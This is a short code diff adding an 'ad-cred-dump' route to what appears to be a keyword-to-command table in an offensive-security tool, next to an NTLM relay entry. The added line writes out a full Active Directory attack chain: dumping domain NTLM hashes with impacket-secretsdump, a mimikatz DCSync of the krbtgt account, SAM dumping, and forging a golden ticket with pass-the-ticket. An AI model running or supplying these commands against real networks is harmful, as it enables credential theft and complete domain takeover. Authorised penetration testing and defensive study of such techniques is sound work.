@@ -312,6 +312,12 @@ const ROUTES = [
     payloads: ["cors"],
   },
   {
+    intent: "ad-cred-dump",
+    keys: ["ad cred dump", "secretsdump", "dcsync", "golden ticket", "ntds.dit"],
+    tools: ["impacket-secretsdump", "mimikatz", "netexec"],
+    cmd: "impacket-secretsdump {domain}/user:pass@{target} -just-dc-ntlm ; mimikatz lsadump::dcsync /domain:<domain> /user:krbtgt ; lsadump::sam ; kerberos::golden /domain:<d> /sid:<SID> /krbtgt:<hash> /user:fake /id:500 /ptt",
+  },
+  {
     intent: "ntlm-relay",
     keys: ["ntlm relay", "ntlmrelayx", "responder", "smb relay", "coerce"],
     tools: ["Responder", "ntlmrelayx", "PetitPotam", "Coercer"],
